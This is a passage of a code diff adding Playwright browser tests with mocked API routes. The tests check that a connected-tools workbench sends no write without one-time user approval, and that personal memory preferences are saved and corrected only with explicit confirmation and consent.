+ await expect(page.getByRole("region",{name:"Activity",exact:true})).toBeVisible();
+ expect(dispatches).toBe(2);expect(mutations).toHaveLength(1);
+});
+
+
+test("native MCP workbench composes two reviewed accounts, copies typed read data and never dispatches a write without approval",async({page})=>{
+ const source="c"+"a".repeat(30),target="c"+"b".repeat(30),hash="a".repeat(64),aid="00000000-0000-4000-8000-000000000921";
+ const lookup={tool_name:"lookup",permission:"read"},update={tool_name:"update",permission:"review"};
+ const accounts=[{connection_id:source,provider_id:"archive",status:"active",label:"Source account"},{connection_id:target,provider_id:"library",status:"active",label:"Destination account"}];
+ let reads=0,prepares=0,writes=0,action=null;
+ await page.context().addCookies([{name:"__Host-dz_csrf",value:"native-test",secure:true,sameSite:"Lax",url:"https://127.0.0.1:5189"}]);
+ await page.route("**/dz/status",r=>r.fulfill({json:{web_cutover_enabled:true}}));
+ await page.route("**/dz/v2/personal/session",r=>r.fulfill({json:{authenticated:true,native_chat_enabled:true}}));
+ await page.route("**/dz/identity/v1/me",r=>r.fulfill({json:{id:"native-owner",display_name:"Native fixture"}}));
+ await page.route("**/dz/v2/personal/conversations",r=>r.fulfill({json:{conversations:[]}}));
+ await page.route("**/dz/v2/personal/archive/conversations?*",r=>r.fulfill({json:{conversations:[],next_offset:null}}));
+ await page.route("**/dz/internal/mcp/providers",r=>r.fulfill({json:{providers:[{provider_id:"archive",description:"Source",requested_scopes:[],native_tools:true},{provider_id:"library",description:"Destination",requested_scopes:[],native_tools:true}]}}));
+ await page.route("**/dz/internal/mcp/connections",r=>r.fulfill({json:{connections:accounts}}));
+ for(const [account,tool,properties,required] of [[source,lookup,{},[]],[target,update,{value:{type:"integer",minimum:0,maximum:10}},["value"]]]){
+  const base="**/dz/internal/mcp/connections/"+account+"/native-tools";
+  await page.route(base,r=>r.fulfill({json:{tools:[tool]}}));
+  await page.route(base+"/describe",r=>{expect(r.request().postDataJSON()).toEqual({tool_name:tool.tool_name});return r.fulfill({json:{account_id:account,...tool,schema_sha256:hash,input_schema:{type:"object",properties,required,additionalProperties:false},description:"Reviewed fixture"}});});
+ }
+ await page.route("**/dz/internal/mcp/connections/"+source+"/native-tools/submit",r=>{
+  reads++;expect(r.request().postDataJSON()).toEqual({tool_name:"lookup",permission:"read",schema_sha256:hash,arguments:{}});
+  return r.fulfill({json:{kind:"read",receipt:{status:"completed",provider_id:source,capability_id:"lookup",schema_sha256:hash,result_sha256:hash,arguments_sha256:hash},result_truncated:false,result:{structuredContent:{rows:[{name:"Example",value:7}]}}}});
+ });
+ await page.route("**/dz/internal/mcp/connections/"+target+"/native-tools/submit",r=>{
+  prepares++;expect(r.request().postDataJSON()).toEqual({tool_name:"update",permission:"review",schema_sha256:hash,arguments:{value:7}});
+  action={action_id:aid,approval_digest:hash,provider_id:"library",tool_name:"update",account_label:"Destination account",connection_id:target,state:"pending",expires_at:new Date(Date.now()+600000).toISOString(),arguments:{value:7},required_scopes:["write"],schema_sha256:hash};
+  return r.fulfill({json:{kind:"review",approval:action}});
+ });
+ await page.route("**/dz/internal/mcp/actions",r=>r.fulfill({json:{enabled:true,actions:action?[action]:[]}}));
+ await page.route("**/dz/internal/mcp/actions/"+aid+"/approve",r=>{writes++;expect(r.request().postDataJSON()).toEqual({approval_digest:hash});action={...action,state:"completed"};return r.fulfill({json:action});});
+ await page.goto("/app");
+ await page.getByRole("navigation",{name:"Main navigation"}).getByRole("button",{name:"Apps",exact:true}).click();
+ const workspace=page.getByRole("region",{name:"Native connected tools",exact:true});
+ const open=async(account,name)=>{
+  await workspace.getByLabel("Native tool account").selectOption(account);
+  await workspace.getByRole("button",{name:"Discover reviewed native tools"}).click();
+  await workspace.getByLabel("Reviewed tool",{exact:true}).selectOption(name);
+  await workspace.getByRole("button",{name:"Open native tool",exact:true}).click();
+ };
+ await open(source,"lookup");
+ await open(target,"update");
+ const a=workspace.getByRole("region",{name:"Native tool lookup",exact:true}),b=workspace.getByRole("region",{name:"Native tool update",exact:true});
+ await expect(a).toBeVisible();await expect(b).toBeVisible();
+ expect(reads+prepares+writes).toBe(0);
+ await a.getByRole("button",{name:"Run reviewed read"}).click();
+ await expect(a.getByRole("table",{name:"Native tool result table"})).toContainText("Example");
+ await a.getByLabel("Result field",{exact:true}).selectOption("value");
+ await a.getByRole("button",{name:"Stage selected value"}).click();
+ await b.getByLabel("Destination field").selectOption("value");
+ await b.getByRole("button",{name:"Copy staged value to arguments"}).click();
+ await expect(b.getByRole("spinbutton")).toHaveValue("7");
+ expect(reads).toBe(1);expect(prepares+writes).toBe(0);
+ await b.getByRole("button",{name:"Prepare action for approval"}).click();
+ await expect(b.getByRole("button",{name:"Approve once"})).toBeVisible();
+ expect(prepares).toBe(1);expect(writes).toBe(0);
+ await b.getByRole("button",{name:"Approve once"}).click();
+ await expect.poll(()=>writes).toBe(1);
+ await expect(b.getByRole("button",{name:"Prepare action for approval"})).toBeDisabled();
+});
+
+
+for(const scenario of [
+ {name:"response detail",text:"I prefer concise answers.",category:"answer_detail",value:"concise",label:"Concise",correction:"I prefer detailed answers.",correctedValue:"detailed",correctedLabel:"Detailed"},
+ {name:"execution priority",text:"I prefer low-cost execution.",category:"execution_tradeoff",value:"economy",label:"Cost efficiency",correction:"I prefer quality-first execution.",correctedValue:"quality",correctedLabel:"Quality first"}
+]){
+test("personal intelligence controls require explicit preference confirmation, persist account consent and expose corrections: "+scenario.name,async({page})=>{
+ const cid="00000000-0000-4000-8000-000000000731",text=scenario.text,digest="a".repeat(64),correctedDigest="b".repeat(64);
+ let settings={revision:0,recall_enabled:true,suggestions_enabled:false,history_enabled:false},memories=[],confirmed=0,settingsWrites=0,corrections=0,suggestions=0;
+ const profile=()=>({source:"explicit_recall_enabled_memories",preferences:settings.recall_enabled&&memories.some(m=>m.recall_in_chat)?{[scenario.category]:{status:"explicit",value:memories[0].content===text?scenario.value:scenario.correctedValue,memory_ids:[memories[0].id]}}:{}});
+ await page.context().addCookies([{name:"__Host-dz_csrf",value:"memory-test",secure:true,sameSite:"Lax",url:"https://127.0.0.1:5189"}]);
+ await page.route("**/dz/status",r=>r.fulfill({json:{web_cutover_enabled:true}}));
+ await page.route("**/dz/v2/personal/session",r=>r.fulfill({json:{authenticated:true,native_chat_enabled:true}}));
+ await page.route("**/dz/identity/v1/me",r=>r.fulfill({json:{id:"memory-owner",display_name:"Memory fixture"}}));
+ await page.route("**/dz/v2/personal/conversations",r=>r.fulfill({json:{conversations:[{id:cid,title:"Response preference",updated_at:"2026-12-12T00:00:00Z"}]}}));
+ await page.route("**/dz/v2/personal/archive/conversations?*",r=>r.fulfill({json:{conversations:[],next_offset:null}}));
+ await page.route("**/dz/v2/personal/conversations/"+cid+"/messages",r=>r.fulfill({json:{messages:[{role:"user",content:text},{role:"assistant",content:"Understood."}]}}));
+ await page.route("**/dz/v2/personal/memory",r=>{expect(r.request().method()).toBe("GET");return r.fulfill({json:{memories}});});
+ await page.route("**/dz/v2/personal/memory/profile",r=>r.fulfill({json:profile()}));
+ await page.route("**/dz/v2/personal/memory/settings",r=>{
+  if(r.request().method()==="PATCH"){
+   const body=r.request().postDataJSON();
+   expect(body.expected_revision).toBe(settings.revision);expect(r.request().headers()["x-dz-csrf"]).toBe("memory-test");
+   const {expected_revision,...rest}=body;settings={revision:expected_revision+1,...rest};settingsWrites++;
+  }
+  return r.fulfill({json:settings});
+ });
+ await page.route("**/dz/v2/personal/memory/suggest",r=>{
+  suggestions++;expect(settings.suggestions_enabled).toBe(true);expect(r.request().postDataJSON()).toEqual({content:text});
+  return r.fulfill({json:{candidate:memories.length?null:{content:text,category:scenario.category,value:scenario.value,requires_confirmation:true},settings_revision:settings.revision,recall_enabled:settings.recall_enabled}});
+ });
+ await page.route("**/dz/v2/personal/memory/confirm-preference",r=>{
+  confirmed++;const body=r.request().postDataJSON();
+  expect(body.expected_revision).toBe(settings.revision);expect(body.content).toBe(text);expect(body.recall_in_chat).toBe(true);expect(body.consent).toBe(true);
+  const m={id:body.id,content:body.content,recall_in_chat:true,sha256:digest};memories=[m];
+  return r.fulfill({json:{memory:m,already_saved:false}});
+ });
+ await page.route("**/dz/v2/personal/memory/*",r=>{
+  // Specific routes are registered after this catch-all below.
+  if(r.request().method()==="PATCH"&&memories.some(m=>r.request().url().endsWith("/"+m.id))){
+   corrections++;const body=r.request().postDataJSON();expect(body.expected_sha256).toBe(digest);expect(body.consent).toBe(true);
+   memories=[{...memories[0],content:body.content,recall_in_chat:body.recall_in_chat,sha256:correctedDigest}];
+   return r.fulfill({json:memories[0]});
+  }
+  return r.fallback();
+ });
+ await page.goto("/app");
+ await expect(page.getByText(text,{exact:true})).toBeVisible();
+ await expect(page.getByRole("button",{name:"Remember this preference?"})).toHaveCount(0);
+ const nav=page.getByRole("navigation",{name:"Main navigation"});
+ await nav.getByRole("button",{name:"Personal memory"}).click();
+ const panel=page.getByRole("region",{name:"Personal memory",exact:true}),controls=panel.getByRole("region",{name:"Personal intelligence settings"});
+ await controls.getByLabel("Suggest remembering explicit preferences").check();
+ await controls.getByLabel("Allow relevant excerpts from earlier conversations").check();
+ expect(settingsWrites).toBe(0);expect(confirmed).toBe(0);
+ await controls.getByRole("button",{name:"Save memory settings"}).click();
+ await expect(controls.getByText("Memory settings saved and read back.")).toBeVisible();
+ expect(settingsWrites).toBe(1);expect(settings.history_enabled).toBe(true);
+ await panel.getByRole("button",{name:"Back to chat"}).click();
+ const suggestion=page.getByRole("region",{name:"Optional memory suggestion"});
+ await suggestion.getByRole("button",{name:"Remember this preference?"}).click();
+ expect(confirmed).toBe(0);await expect(suggestion.getByText(text,{exact:true})).toBeVisible();
+ await suggestion.getByRole("button",{name:"Confirm and remember"}).click();
+ await expect(suggestion.getByText("Preference saved for future conversations.")).toBeVisible();expect(confirmed).toBe(1);
+ await nav.getByRole("button",{name:"Personal memory"}).click();
+ await expect(panel.getByRole("region",{name:"Confirmed personal preferences"}).getByText(scenario.label,{exact:true})).toBeVisible();
+ await panel.getByRole("button",{name:"Edit memory",exact:true}).click();
+ await panel.getByLabel("Memory content").fill(scenario.correction);
+ await panel.getByRole("button",{name:"Save correction"}).click();
+ await expect(panel.getByRole("region",{name:"Confirmed personal preferences"}).getByText(scenario.correctedLabel,{exact:true})).toBeVisible();
+ expect(corrections).toBe(1);expect(memories).toHaveLength(1);expect(confirmed).toBe(1);expect(suggestions).toBeGreaterThanOrEqual(1);
+});
+}
